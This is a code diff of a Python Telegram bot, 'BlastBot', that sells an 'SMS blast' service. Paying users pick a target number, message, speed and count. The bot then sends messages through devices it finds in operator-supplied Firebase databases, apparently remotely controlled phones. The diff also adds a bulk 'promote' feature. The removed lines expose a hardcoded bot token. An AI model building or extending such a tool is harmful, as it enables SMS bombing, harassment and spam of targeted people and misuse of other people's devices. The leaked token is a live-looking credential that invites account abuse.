@@ -1,3057 +1,2342 @@
-import asyncio, json, os, time, logging, random, string, threading
-from datetime import datetime
-from copy import deepcopy
-from collections import defaultdict
-
-
+import asyncio, json, os, time, logging, random, string, threading, sqlite3, gzip, re
+from datetime import datetime, timedelta, timezone
 import aiohttp
-from keep_alive import keep_alive   # 👈 ye line add karo
+from keep_alive import keep_alive
 from aiogram import Bot, Dispatcher, F, Router
-import aiohttp
-from aiogram import Bot, Dispatcher, F, Router
-from aiogram.client.default import DefaultBotProperties
-from aiogram.types import (
-    Message, CallbackQuery,
-    InlineKeyboardMarkup, InlineKeyboardButton,
-    ReplyKeyboardMarkup, KeyboardButton,
-    ChatMemberUpdated,
-    FSInputFile
-)
+from aiogram.types import (Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
+    ReplyKeyboardMarkup, KeyboardButton, FSInputFile)
 from aiogram.filters import Command, CommandStart
 from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.storage.memory import MemoryStorage
 from aiogram.exceptions import TelegramBadRequest
 
-logging.basicConfig(
-    level=logging.INFO,
-    format="%(asctime)s [%(levelname)s] %(name)s — %(message)s",
-    datefmt="%H:%M:%S"
-)
+logging.basicConfig(level=logging.INFO,
+    format="%(asctime)s [%(levelname)s] %(name)s — %(message)s", datefmt="%H:%M:%S")
 log = logging.getLogger("BlastBot")
 
-# ========== PREMIUM EMOJI IDs ==========
-EMOJI_FIRE = "5289722755871162900"
-EMOJI_STAR = "5372849966689566579"
-EMOJI_ROCKET = "5359664288241829619"
-EMOJI_CROWN = "6237927637906364256"
-EMOJI_SHIELD = "6235476345451716705"
-EMOJI_MONEY = "6244678063775289843"
-EMOJI_PHONE = "6239930832128056797"
-EMOJI_CHECK = "4958689671950369798"
-EMOJI_CROSS = "4958900559139570572"
-EMOJI_WARNING = "4958526153955476488"
-EMOJI_LOCK = "4956719506027185156"
-EMOJI_GIFT = "5084613633418199991"
-EMOJI_BELL = "5098265504796115765"
-EMOJI_GEAR = "5116414868357907335"
-EMOJI_VIDEO = "5372849966689566579"
+# ============ ENV ============
+BOT_TOKEN = os.getenv("BOT_TOKEN")
+if not BOT_TOKEN: raise ValueError("BOT_TOKEN env variable REQUIRED!")
+LOG_CHANNEL_ID = int(os.getenv("LOG_CHANNEL_ID", "0"))
+MAIN_OWNER = int(os.getenv("MAIN_OWNER", "0"))
+if not MAIN_OWNER: raise ValueError("MAIN_OWNER env variable REQUIRED!")
+SUPER_ADMINS = [int(x) for x in os.getenv("SUPER_ADMINS", "").split(",") if x.strip()]
+SUPER_ADMIN_NAME = "CLOWN"
+SUPER_ADMIN_LINK = "https://t.me/CLOWN_XD_OP"
+IST = timezone(timedelta(hours=5, minutes=30))
 
+# ============ EMOJIS ============
+EMOJI_FIRE="5289722755871162900"; EMOJI_STAR="5372849966689566579"; EMOJI_ROCKET="5359664288241829619"
+EMOJI_CROWN="6237927637906364256"; EMOJI_SHIELD="6235476345451716705"; EMOJI_MONEY="6244678063775289843"
+EMOJI_PHONE="6239930832128056797"; EMOJI_CHECK="4958689671950369798"; EMOJI_CROSS="4958900559139570572"
+EMOJI_WARNING="4958526153955476488"; EMOJI_LOCK="4956719506027185156"; EMOJI_GIFT="5084613633418199991"
+EMOJI_BELL="5098265504796115765"; EMOJI_GEAR="5116414868357907335"; EMOJI_VIDEO="5372849966689566579"
 FIRE_EFFECT_ID = "5104841245755180586"
+
+SPEED_FAST=0.05; SPEED_MEDIUM=0.2; SPEED_SLOW=0.5; SPEED_DEFAULT=SPEED_MEDIUM
+_DATA_FILE="blast_data.json"; _DATA_FILE_GZ="blast_data.json.gz"; _FB_DB_FILE="firebases.db"
+_VERSION="v5.0"; _PROGRESS_UPDATE_INTERVAL=3.0; _PROMOTE_MAX=10000
+
+_FB_LOCK = threading.Lock()
+_HTTP_SESSION = None
+_HTTP_HEADERS = {"Accept-Encoding":"gzip, deflate, br","User-Agent":"BlastBot/5.0","Connection":"keep-alive"}
+
+async def get_http():
+    global _HTTP_SESSION
+    if _HTTP_SESSION is None or _HTTP_SESSION.closed:
+        _HTTP_SESSION = aiohttp.ClientSession(
+            connector=aiohttp.TCPConnector(limit=25, limit_per_host=8, ttl_dns_cache=600),
+            headers=_HTTP_HEADERS, timeout=aiohttp.ClientTimeout(total=15, connect=8))
+    return _HTTP_SESSION
+
+async def close_http():
+    global _HTTP_SESSION
+    if _HTTP_SESSION and not _HTTP_SESSION.closed: await _HTTP_SESSION.close()
 
 SMALL_CAPS_MAP = str.maketrans(
     "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789",
-    "ᴀʙᴄᴅᴇғɢʜɪᴊᴋʟᴍɴᴏᴘǫʀsᴛᴜᴠᴡxʏᴢᴀʙᴄᴅᴇғɢʜɪᴊᴋʟᴍɴᴏᴘǫʀsᴛᴜᴠᴡxʏᴢ0123456789"
-)
+    "ᴀʙᴄᴅᴇғɢʜɪᴊᴋʟᴍɴᴏᴘǫʀsᴛᴜᴠᴡxʏᴢᴀʙᴄᴅᴇғɢʜɪᴊᴋʟᴍɴᴏᴘǫʀsᴛᴜᴠᴡxʏᴢ0123456789")
 
-def sc(text: str) -> str:
-    return text.translate(SMALL_CAPS_MAP)
+def sc(t): return t.translate(SMALL_CAPS_MAP)
+def em(eid, fb="⭐"): return f'<tg-emoji emoji-id="{eid}">{fb}</tg-emoji>' if eid else fb
 
-def em(emoji_id: str, fallback: str = "⭐") -> str:
-    if emoji_id:
-        return f'<tg-emoji emoji-id="{emoji_id}">{fallback}</tg-emoji>'
-    return fallback
+def btn(text, cb, eid=None, fe=""):
+    label = f"{fe} {sc(text)}".strip() if (fe and not eid) else sc(text)
+    return InlineKeyboardButton(text=label, callback_data=cb, icon_custom_emoji_id=eid) if eid \
+        else InlineKeyboardButton(text=label, callback_data=cb)
 
-def btn(text: str, callback_data: str, emoji_id: str = None, fallback_emoji: str = "") -> InlineKeyboardButton:
-    label = f"{fallback_emoji} {sc(text)}".strip() if (fallback_emoji and not emoji_id) else sc(text)
-    if emoji_id:
-        return InlineKeyboardButton(text=label, callback_data=callback_data, icon_custom_emoji_id=emoji_id)
-    return InlineKeyboardButton(text=label, callback_data=callback_data)
+def btn_url(text, url, eid=None, fe=""):
+    label = f"{fe} {sc(text)}".strip() if (fe and not eid) else sc(text)
+    return InlineKeyboardButton(text=label, url=url, icon_custom_emoji_id=eid) if eid \
+        else InlineKeyboardButton(text=label, url=url)
 
-def btn_url(text: str, url: str, emoji_id: str = None, fallback_emoji: str = "") -> InlineKeyboardButton:
-    label = f"{fallback_emoji} {sc(text)}".strip() if (fallback_emoji and not emoji_id) else sc(text)
-    if emoji_id:
-        return InlineKeyboardButton(text=label, url=url, icon_custom_emoji_id=emoji_id)
-    return InlineKeyboardButton(text=label, url=url)
+def kb(*rows):
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text=t, callback_data=c) for t, c in row] for row in rows])
 
-def style_btn(text: str, style: str = "primary", request_contact: bool = False, request_location: bool = False) -> KeyboardButton:
-    kb_btn = KeyboardButton(text=sc(text), request_contact=request_contact, request_location=request_location)
-    if style in ["primary", "success", "danger"]:
-        setattr(kb_btn, "style", style)
-    return kb_btn
+def fmt_time(ts): return datetime.fromtimestamp(ts).strftime("%d/%m/%Y %H:%M")
+def fmt_ist(dt): return dt.strftime("%d/%m/%Y %I:%M %p IST")
+def fmt_dur(s):
+    if s < 60: return f"{s}s"
+    if s < 3600: return f"{s//60}m {s%60}s"
+    return f"{s//3600}h {(s%3600)//60}m"
+def mask_num(n): return n if len(n) <= 4 else n[:2] + "******" + n[-4:]
 
-def default_reply_keyboard() -> ReplyKeyboardMarkup:
-    return ReplyKeyboardMarkup(
-        keyboard=[
-            [style_btn("🚀 Start Blast", style="success"), style_btn("📹 Videos", style="primary")],
-            [style_btn("💰 Credits", style="primary"), style_btn("🛑 Stop Blast", style="danger")]
-        ],
-        resize_keyboard=True
-    )
+# ============ SQLITE ============
+def _fb_conn():
+    conn = sqlite3.connect(_FB_DB_FILE, check_same_thread=False)
+    conn.execute("""CREATE TABLE IF NOT EXISTS firebases (id TEXT PRIMARY KEY, url TEXT NOT NULL,
+        label TEXT DEFAULT '', secret TEXT DEFAULT '', created_at INTEGER DEFAULT 0)""")
+    conn.execute("CREATE INDEX IF NOT EXISTS idx_fb ON firebases(created_at)")
+    return conn
 
-MAIN_OWNER = 6761752864
-SUPER_ADMIN_NAME = "CLOWN"
-SUPER_ADMIN_LINK = "https://t.me/CLOWN_XD_OP"
-SUPER_ADMINS = [8962978906]
+def load_firebases():
+    with _FB_LOCK:
+        conn = _fb_conn()
+        try: rows = conn.execute("SELECT id,url,COALESCE(label,''),COALESCE(secret,'') FROM firebases ORDER BY created_at").fetchall()
+        finally: conn.close()
+    return [{"id":r[0],"url":r[1],"label":r[2],"secret":r[3]} for r in rows]
 
-BOT_TOKEN = "8954135738:AAHAoEYzbga205NBIXuoZIkER6EIVWz21mk"
-LOG_CHANNEL_ID = -1003992077947
-
-_DATA_FILE = "blast_data.json"
-_VERSION = "v3.3-SECRET"
-_PROGRESS_UPDATE_INTERVAL = 1.0
-_SEND_DELAY = 0.3
-_BACKGROUND_SCAN_INTERVAL = 60.0
-
-SPEED_FAST = 0.05
-SPEED_MEDIUM = 0.2
-SPEED_SLOW = 0.5
-SPEED_DEFAULT = SPEED_MEDIUM
-
-async def send_fire_effect_private(bot: Bot, chat_id: int):
-    try:
-        async with aiohttp.ClientSession() as session:
-            url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
-            payload = {"chat_id": chat_id, "text": "🔥", "message_effect_id": FIRE_EFFECT_ID}
-            async with session.post(url, json=payload, timeout=5) as resp:
-                res = await resp.json()
-                if res.get("ok"):
-                    msg_id = res["result"]["message_id"]
-                    await asyncio.sleep(2)
-                    del_url = f"https://api.telegram.org/bot{BOT_TOKEN}/deleteMessage"
-                    await session.post(del_url, json={"chat_id": chat_id, "message_id": msg_id})
-    except Exception as e:
-        log.warning(f"Fire Effect Trigger Failed: {e}")
-
-async def send_channel_log(bot: Bot, text: str):
-    try:
-        await bot.send_message(LOG_CHANNEL_ID, text, parse_mode="HTML")
-    except Exception as e:
-        log.error(f"Failed to send channel log: {e}")
-
-class UserSession:
-    __slots__ = ['uid', 'cancelled', 'sent', 'failed', 'task', 'start_time', 'lock', 'number', 'target_uid']
-
-    def __init__(self, uid: int):
-        self.uid = uid
-        self.cancelled = False
-        self.sent = 0
-        self.failed = 0
-        self.task = None
-        self.start_time = time.time()
-        self.lock = asyncio.Lock()
-        self.number = None
-        self.target_uid = None
-
-USER_SESSIONS = {}
-SESSIONS_LOCK = asyncio.Lock()
-CACHED_DEVICES = []
-LAST_SCAN_TIME = 0
-SCANNING_IN_PROGRESS = False
-SCAN_STATUS = f"{em(EMOJI_WARNING, '⏳')} ɴᴏᴛ sᴛᴀʀᴛᴇᴅ"
-DEVICE_HEALTH_LOG = []
-FB_DEVICE_COUNTS = {}
-SCAN_LOCK = asyncio.Lock()
-PROTECTED_NUMBERS = {}
-
-class S(StatesGroup):
-    send_number = State()
-    send_message = State()
-    send_speed = State()
-    send_count = State()
-    owner_send_number = State()
-    owner_send_message = State()
-    owner_send_speed = State()
-    owner_send_count = State()
-    admin_send_number = State()
-    admin_send_message = State()
-    admin_send_speed = State()
-    admin_send_count = State()
-    redeem_code = State()
-    add_firebase = State()
-    add_firebase_file = State()
-    add_owner = State()
-    add_admin = State()
-    ban_user = State()
-    unban_user = State()
-    broadcast = State()
-    fj_add_channel = State()
-    fj_add_link = State()
-    add_plan_name = State()
-    add_plan_price = State()
-    add_plan_credits = State()
-    add_plan_link = State()
-    add_credits_uid = State()
-    add_credits_amount = State()
-    deduct_credits_uid = State()
-    deduct_credits_amount = State()
-    gen_redeem_credits = State()
-    gen_redeem_uses = State()
-    set_ref_credits = State()
-    protect_number = State()
-    track_number = State()
-    transfer_credits_uid = State()
-    transfer_credits_amount = State()
-    add_all_credits_amount = State()
-    deduct_all_credits_amount = State()
-    add_video = State()
-
-def _default_data() -> dict:
-    return {
-        "owners": [MAIN_OWNER],
-        "admins": [],
-        "banned": [],
-        "free_mode": False,
-        "approved": [],
-        "firebases": [],
-        "users": {},
-        "stats": {"total_sent": 0, "total_failed": 0, "api_usage": {}},
-        "premium": {"ref_credits": 3},
-        "force_join": {"enabled": False, "channels": []},
-        "pricing": {"plans": []},
-        "redeem_codes": {},
-        "settings": {"ref_credits": 3, "max_owners": 6},
-        "sms_history": {},
-        "activity_log": [],
-        "protected_numbers": {},
-        "videos": []
-    }
-
-def load() -> dict:
-    if os.path.exists(_DATA_FILE):
+def upsert_fb(fb):
+    with _FB_LOCK:
+        conn = _fb_conn()
         try:
-            with open(_DATA_FILE, "r", encoding="utf-8") as f:
-                data = json.load(f)
+            conn.execute("INSERT INTO firebases (id,url,label,secret,created_at) VALUES (?,?,?,?,?) "
+                "ON CONFLICT(id) DO UPDATE SET url=excluded.url,label=excluded.label,secret=excluded.secret",
+                (fb["id"],fb["url"],fb.get("label",""),fb.get("secret",""),int(time.time())))
+            conn.commit()
+        finally: conn.close()
+
+def bulk_import_fb(fbs):
+    with _FB_LOCK:
+        conn = _fb_conn()
+        try:
+            n = 0
+            for fb in fbs:
+                conn.execute("INSERT OR IGNORE INTO firebases (id,url,label,secret,created_at) VALUES (?,?,?,?,?)",
+                    (fb["id"],fb["url"],fb.get("label",""),fb.get("secret",""),int(time.time())))
+                n += 1
+            conn.commit(); return n
+        finally: conn.close()
+
+def del_fb(fid):
+    with _FB_LOCK:
+        conn = _fb_conn()
+        try:
+            cur = conn.execute("DELETE FROM firebases WHERE id=?", (fid,))
+            conn.commit(); return cur.rowcount > 0
+        finally: conn.close()
+
+# ============ DATA ============
+def _default_data():
+    return {"owners":[MAIN_OWNER],"admins":[],"banned":[],"free_mode":False,"approved":[],
+        "users":{},"stats":{"total_sent":0,"total_failed":0,"api_usage":{}},
+        "premium":{"ref_credits":3},"force_join":{"enabled":False,"channels":[]},
+        "pricing":{"plans":[]},"redeem_codes":{},"settings":{"ref_credits":3,"max_owners":6},
+        "sms_history":{},"activity_log":[],"protected_numbers":{},"videos":[],
+        "promote":{"demo_number":"","message":"","example_prefix":"","amount":0,"speed":SPEED_MEDIUM},
+        "promote_schedules":{}}
+
+def load():
+    path = _DATA_FILE_GZ if os.path.exists(_DATA_FILE_GZ) else _DATA_FILE
+    if os.path.exists(path):
+        try:
+            if path.endswith(".gz"):
+                with gzip.open(path, "rb") as f: data = json.loads(f.read().decode("utf-8"))
+            else:
+                with open(path, "r", encoding="utf-8") as f: data = json.load(f)
+            old = data.pop("firebases", [])
+            if old: bulk_import_fb(old)
             default = _default_data()
             for k, v in default.items():
-                if k not in data:
-                    data[k] = v
-            if MAIN_OWNER not in data.get("owners", []):
-                data["owners"].insert(0, MAIN_OWNER)
+                if k not in data: data[k] = v
+            if MAIN_OWNER not in data.get("owners", []): data["owners"].insert(0, MAIN_OWNER)
             for uid_str, u in data.get("users", {}).items():
-                if "credits" not in u:
-                    u["credits"] = 0
-                if "sms_history" not in u:
-                    u["sms_history"] = []
-            for fb in data.get("firebases", []):
-                if "secret" not in fb:
-                    fb["secret"] = ""
+                u.setdefault("credits", 0); u.setdefault("sms_history", [])
+            data["firebases"] = load_firebases()
             return data
-        except Exception as e:
-            log.error(f"Load error: {e}")
-    d = _default_data()
-    save(d)
-    return d
+        except Exception as e: log.error(f"Load: {e}")
+    d = _default_data(); d["firebases"] = []; save(d); return d
 
-def save(d: dict):
-    with open(_DATA_FILE, "w", encoding="utf-8") as f:
-        json.dump(d, f, indent=2, ensure_ascii=False)
+def save(d):
+    payload = {k:v for k,v in d.items() if k != "firebases"}
+    with gzip.open(_DATA_FILE_GZ, "wb", compresslevel=6) as f:
+        f.write(json.dumps(payload, separators=(",", ":"), ensure_ascii=False).encode("utf-8"))
+    if os.path.exists(_DATA_FILE):
+        try: os.remove(_DATA_FILE)
+        except: pass
 
-def reg_user(uid: int, name: str, d: dict) -> bool:
+def reg_user(uid, name, d):
     k = str(uid)
     if k not in d["users"]:
-        d["users"][k] = {
-            "name": name, "uses": 0, "credits": 0,
-            "joined_at": int(time.time()),
-            "refer_code": None, "referred_by": None,
-            "sms_history": []
-        }
+        d["users"][k] = {"name":name,"uses":0,"credits":0,"joined_at":int(time.time()),
+                         "refer_code":None,"referred_by":None,"sms_history":[]}
         return True
     return False
 
-def log_activity(d: dict, action: str, uid: int, details: str = ""):
-    d.setdefault("activity_log", []).append({
-        "timestamp": int(time.time()), "uid": uid, "action": action, "details": details
-    })
-    if len(d["activity_log"]) > 1000:
-        d["activity_log"] = d["activity_log"][-1000:]
+def log_act(d, action, uid, det=""):
+    d.setdefault("activity_log", []).append({"timestamp":int(time.time()),"uid":uid,"action":action,"details":det})
+    if len(d["activity_log"]) > 1000: d["activity_log"] = d["activity_log"][-1000:]
 
-def is_main_owner(uid: int) -> bool:
-    return uid == MAIN_OWNER
+def is_main_owner(uid): return uid == MAIN_OWNER
+def is_owner(uid, d): return uid in d.get("owners", [MAIN_OWNER]) or uid in SUPER_ADMINS
+def is_admin(uid, d): return is_owner(uid, d) or uid in d.get("admins", [])
+def is_banned(uid, d): return uid in d.get("banned", [])
 
-def is_owner(uid: int, d: dict) -> bool:
-    return uid in d.get("owners", [MAIN_OWNER]) or uid in SUPER_ADMINS
-
-def is_admin(uid: int, d: dict) -> bool:
-    return is_owner(uid, d) or uid in d.get("admins", [])
-
-def is_banned(uid: int, d: dict) -> bool:
-    return uid in d.get("banned", [])
-
-def can_use(uid: int, d: dict) -> bool:
-    if is_banned(uid, d):
-        return False
-    if is_admin(uid, d):
-        return True
-    if d.get("free_mode"):
-        return True
-    if uid in d.get("approved", []):
-        return True
+def can_use(uid, d):
+    if is_banned(uid, d): return False
+    if is_admin(uid, d) or d.get("free_mode") or uid in d.get("approved", []): return True
     return False
 
-def role_tag(uid: int, d: dict) -> str:
+def role_tag(uid, d):
     if is_main_owner(uid): return f"{em(EMOJI_CROWN, '👑')} ᴍᴀɪɴ ᴏᴡɴᴇʀ"
     if is_owner(uid, d): return f"{em(EMOJI_CROWN, '🔱')} ᴏᴡɴᴇʀ"
     if uid in d.get("admins", []): return f"{em(EMOJI_SHIELD, '🛡')} ᴀᴅᴍɪɴ"
     if uid in d.get("approved", []): return f"{em(EMOJI_CHECK, '✅')} ᴀᴘᴘʀᴏᴠᴇᴅ"
-    if d.get("free_mode"): return f"{em(EMOJI_GIFT, '🆓')} ғʀᴇᴇ ᴜsᴇʀ"
+    if d.get("free_mode"): return f"{em(EMOJI_GIFT, '🆓')} ғʀᴇᴇ"
     return f"{em(EMOJI_CROSS, '❌')} ɴᴏ ᴀᴄᴄᴇss"
 
-def get_user_credits(uid: int, d: dict) -> int:
-    return d.get("users", {}).get(str(uid), {}).get("credits", 0)
-
-def add_credits(uid: int, amount: int, d: dict):
+def get_credits(uid, d): return d.get("users", {}).get(str(uid), {}).get("credits", 0)
+def add_credits(uid, amt, d):
     k = str(uid)
-    if k not in d.get("users", {}):
-        d["users"][k] = {"credits": 0}
-    d["users"][k]["credits"] = d["users"][k].get("credits", 0) + amount
-
-def deduct_credits(uid: int, amount: int, d: dict) -> bool:
+    if k not in d.get("users", {}): d["users"][k] = {"credits":0}
+    d["users"][k]["credits"] = d["users"][k].get("credits", 0) + amt
+def deduct_credits(uid, amt, d):
     k = str(uid)
-    if k in d.get("users", {}):
-        current = d["users"][k].get("credits", 0)
-        if current >= amount:
-            d["users"][k]["credits"] = current - amount
-            return True
+    if k in d.get("users", {}) and d["users"][k].get("credits", 0) >= amt:
+        d["users"][k]["credits"] -= amt; return True
     return False
 
-def generate_user_refer_code(uid: int, d: dict) -> str:
+def gen_ref_code(uid, d):
     k = str(uid)
-    if k in d.get("users", {}) and d["users"][k].get("refer_code"):
-        return d["users"][k]["refer_code"]
+    if k in d.get("users", {}) and d["users"][k].get("refer_code"): return d["users"][k]["refer_code"]
     while True:
         code = "REF" + "".join(random.choices(string.ascii_uppercase + string.digits, k=8))
-        exists = any(u.get("refer_code") == code for u in d.get("users", {}).values())
-        if not exists:
-            break
-    if k in d.get("users", {}):
-        d["users"][k]["refer_code"] = code
+        if not any(u.get("refer_code") == code for u in d.get("users", {}).values()): break
+    if k in d.get("users", {}): d["users"][k]["refer_code"] = code
     return code
 
-def process_referral(new_uid: int, code: str, d: dict) -> tuple:
-    referrer_uid = None
-    for uid_str, udata in d.get("users", {}).items():
-        if udata.get("refer_code") == code:
-            referrer_uid = int(uid_str)
-            break
-    if not referrer_uid:
-        return False, f"{em(EMOJI_CROSS, '❌')} ɪɴᴠᴀʟɪᴅ ʀᴇғᴇʀʀᴀʟ ᴄᴏᴅᴇ!", None
-    if referrer_uid == new_uid:
-        return False, f"{em(EMOJI_CROSS, '❌')} ᴀᴘɴᴀ ᴄᴏᴅᴇ ᴋʜᴜᴅ ᴜsᴇ ɴᴀʜɪɴ ᴋᴀʀ sᴀᴋᴛᴇ!", None
-    if d["users"].get(str(new_uid), {}).get("referred_by"):
-        return False, f"{em(EMOJI_CROSS, '❌')} ᴀᴀᴘ ᴘᴇʜʟᴇ sᴇ ʀᴇғᴇʀ ʜᴏ ᴄʜᴜᴋᴇ ʜᴀɪɴ!", None
-    ref_credits = d.get("settings", {}).get("ref_credits", 3)
-    add_credits(new_uid, ref_credits, d)
-    add_credits(referrer_uid, ref_credits, d)
-    d["users"][str(new_uid)]["referred_by"] = referrer_uid
-    save(d)
-    return True, f"{em(EMOJI_GIFT, '🎉')} ᴡᴇʟᴄᴏᴍE! ᴀᴀᴘᴋᴏ {ref_credits} ᴄʀᴇᴅɪᴛs ᴍɪʟᴇ ʜᴀɪɴ!", referrer_uid
+def process_ref(new_uid, code, d):
+    ref_uid = None
+    for uid_str, ud in d.get("users", {}).items():
+        if ud.get("refer_code") == code: ref_uid = int(uid_str); break
+    if not ref_uid: return False, "❌ Invalid code!", None
+    if ref_uid == new_uid: return False, "❌ Apna code nahi!", None
+    if d["users"].get(str(new_uid), {}).get("referred_by"): return False, "❌ Already referred!", None
+    rc = d.get("settings", {}).get("ref_credits", 3)
+    add_credits(new_uid, rc, d); add_credits(ref_uid, rc, d)
+    d["users"][str(new_uid)]["referred_by"] = ref_uid; save(d)
+    return True, f"🎉 +{rc} credits!", ref_uid
 
-async def send_random_video(bot: Bot, chat_id: int, caption: str = ""):
-    d = load()
-    videos = d.get("videos", [])
-    if videos:
-        video_item = random.choice(videos)
-        try:
-            await bot.send_video(chat_id, video=video_item, caption=caption, parse_mode="HTML")
-        except Exception as e:
-            log.error(f"Failed to send random video: {e}")
+# ============ SESSIONS ============
+class UserSession:
+    __slots__ = ['uid','cancelled','sent','failed','task','start_time','lock','number']
+    def __init__(self, uid):
+        self.uid=uid; self.cancelled=False; self.sent=0; self.failed=0
+        self.task=None; self.start_time=time.time(); self.lock=asyncio.Lock(); self.number=None
 
-def kb(*rows) -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text=t, callback_data=c) for t, c in row]
-        for row in rows
-    ])
+USER_SESSIONS = {}; SESSIONS_LOCK = asyncio.Lock()
+CACHED_DEVICES = []; LAST_SCAN_TIME = 0
+SCAN_STATUS = f"{em(EMOJI_CHECK, '🟢')} ᴍᴀɴᴜᴀʟ ʀᴇғʀᴇsʜ"
+FB_DEVICE_COUNTS = {}; PROTECTED_NUMBERS = {}
+_FB_ETAGS = {}; _FB_DEVICE_CACHE = {}; PROMOTE_SCHEDULE_TASKS = {}
 
-def speed_kb(prefix: str) -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [
-            btn("ғᴀsᴛ", f"{prefix}:speed:fast", EMOJI_ROCKET, "🚀"),
-            btn("ᴍᴇᴅɪᴜᴍ", f"{prefix}:speed:medium", EMOJI_STAR, "⚡"),
-            btn("sʟᴏᴡ", f"{prefix}:speed:slow", EMOJI_PHONE, "🐢")
-        ],
-        [btn("ᴄᴀɴᴄᴇʟ", f"{prefix}:home", EMOJI_CROSS, "❌")]
-    ])
+class S(StatesGroup):
+    send_number=State(); send_message=State(); send_speed=State(); send_count=State()
+    owner_send_number=State(); owner_send_message=State(); owner_send_speed=State(); owner_send_count=State()
+    admin_send_number=State(); admin_send_message=State(); admin_send_speed=State(); admin_send_count=State()
+    redeem_code=State(); add_firebase=State(); add_firebase_file=State()
+    add_owner=State(); add_admin=State(); ban_user=State(); broadcast=State()
+    fj_add_channel=State(); fj_add_link=State()
+    add_plan_name=State(); add_plan_price=State(); add_plan_credits=State(); add_plan_link=State()
+    add_credits_uid=State(); add_credits_amount=State()
+    deduct_credits_uid=State(); deduct_credits_amount=State()
+    gen_redeem_credits=State(); gen_redeem_uses=State()
+    protect_number=State(); track_number=State()
+    transfer_credits_uid=State(); transfer_credits_amount=State()
+    add_all_credits_amount=State(); deduct_all_credits_amount=State()
+    add_video=State()
+    promote_demo=State(); promote_msg=State(); promote_prefix=State(); promote_amount=State()
+    promote_schedule_time=State()
 
-def progress_bar(current: int, total: int, width: int = 20) -> str:
-    if total <= 0:
-        return "░" * width
-    filled = min(width, int(width * current / total))
-    return "█" * filled + "░" * (width - filled)
-
-def progress_text(sent: int, failed: int, total: int, credits: int = None, speed_label: str = "⚡ MEDIUM") -> str:
-    bar = progress_bar(sent + failed, total)
-    percent = int(((sent + failed) / total) * 100) if total > 0 else 0
-    lines = [
-        f"{em(EMOJI_WARNING, '⏳')} <b>{sc('sending sms...')}</b>\n",
-        f"{bar} <b>{percent}%</b>\n",
-        f"{em(EMOJI_CHECK, '✅')} sᴇɴᴛ: <b>{sent}</b>",
-        f"{em(EMOJI_CROSS, '❌')} ғᴀɪʟᴇᴅ: <b>{failed}</b>",
-        f"{em(EMOJI_STAR, '📊')} ᴘʀᴏɢʀᴇss: <b>{sent + failed}</b> / <b>{total}</b>",
-        f"{em(EMOJI_ROCKET, '⚡')} sᴘᴇᴇᴅ: <b>{speed_label}</b>\n",
-    ]
-    if credits is not None:
-        lines.append(f"{em(EMOJI_MONEY, '💳')} ᴄʀᴇᴅɪᴛs ʟᴇғᴛ: <b>{credits}</b>")
-    lines.append(f"\n<i>{em(EMOJI_WARNING, '🛑')} sᴛᴏᴘ ʙᴜᴛᴛᴏɴ ᴅᴀʙᴀʏᴇɪɴ ᴀɢᴀʀ ʙᴇᴇᴄʜ ᴍᴇɪɴ ʀᴏᴋɴᴀ ʜᴏ.</i>")
-    return "\n".join(lines)
-
-def stop_send_kb() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴛᴏᴘ sᴇɴᴅɪɴɢ", "user:stop_send", EMOJI_CROSS, "🛑")]
-    ])
-
-def mask_number(number: str) -> str:
-    if len(number) <= 4:
-        return number
-    return number[:2] + "******" + number[-4:]
-
-def get_scan_status() -> str:
-    global SCAN_STATUS, CACHED_DEVICES, LAST_SCAN_TIME, SCANNING_IN_PROGRESS
-
-    if SCANNING_IN_PROGRESS:
-        return f"{em(EMOJI_WARNING, '⏳')} sᴄᴀɴɴɪɴɢ..."
-
-    if not CACHED_DEVICES:
-        return f"{em(EMOJI_CROSS, '🔴')} ɴᴏ ᴅᴇᴠɪᴄᴇs"
-
-    device_count = len(CACHED_DEVICES)
-    time_diff = time.time() - LAST_SCAN_TIME
-
-    if time_diff < 60:
-        return f"{em(EMOJI_CHECK, '🟢')} {device_count} ᴅᴇᴠɪᴄᴇs"
-    elif time_diff < 300:
-        return f"{em(EMOJI_WARNING, '🟡')} {device_count} ᴅᴇᴠɪᴄᴇs ({int(time_diff/60)}ᴍ ᴏʟᴅ)"
-    else:
-        return f"{em(EMOJI_CROSS, '🔴')} {device_count} ᴅᴇᴠɪᴄᴇs ({int(time_diff/60)}ᴍ ᴏʟᴅ)"
-
-async def background_firebase_scanner(bot: Bot):
-    global CACHED_DEVICES, LAST_SCAN_TIME, SCANNING_IN_PROGRESS, SCAN_STATUS, DEVICE_HEALTH_LOG
-
-    log.info("Background Firebase Scanner STARTED")
-    first_scan_done = False
-
-    while True:
-        async with SCAN_LOCK:
-            if SCANNING_IN_PROGRESS:
-                await asyncio.sleep(5)
-                continue
-            SCANNING_IN_PROGRESS = True
-
-        SCAN_STATUS = f"{em(EMOJI_WARNING, '🔍')} sᴄᴀɴɴɪɴɢ ғɪʀᴇʙᴀsᴇ ᴀᴘɪs..."
-        start_scan = time.time()
-
-        try:
-            d = load()
-            fbs = d.get("firebases", [])
-
-            if not fbs:
-                SCAN_STATUS = f"{em(EMOJI_WARNING, '⚠️')} ɴᴏ ғɪʀᴇʙᴀsᴇ ᴅʙs ᴄᴏɴғɪɢᴜʀᴇᴅ"
-                CACHED_DEVICES = []
-                async with SCAN_LOCK:
-                    SCANNING_IN_PROGRESS = False
-                await asyncio.sleep(_BACKGROUND_SCAN_INTERVAL)
-                continue
-
-            devices = await get_all_online_devices(d)
-            scan_duration = time.time() - start_scan
-
-            CACHED_DEVICES = devices
-
-            for fb in fbs:
-                fb_id = fb["id"]
-                fb_label = fb.get("label", fb["url"][:30])
-                fb_online = sum(1 for dv in devices if dv["fb_id"] == fb_id)
-                FB_DEVICE_COUNTS[fb_id] = {
-                    "label": fb_label,
-                    "online": fb_online,
-                    "last_update": int(time.time())
-                }
-            LAST_SCAN_TIME = time.time()
-
-            health_entry = {
-                "timestamp": int(time.time()),
-                "devices_found": len(devices),
-                "dbs_scanned": len(fbs),
-                "duration_sec": round(scan_duration, 2),
-                "status": "healthy" if devices else "no_devices"
-            }
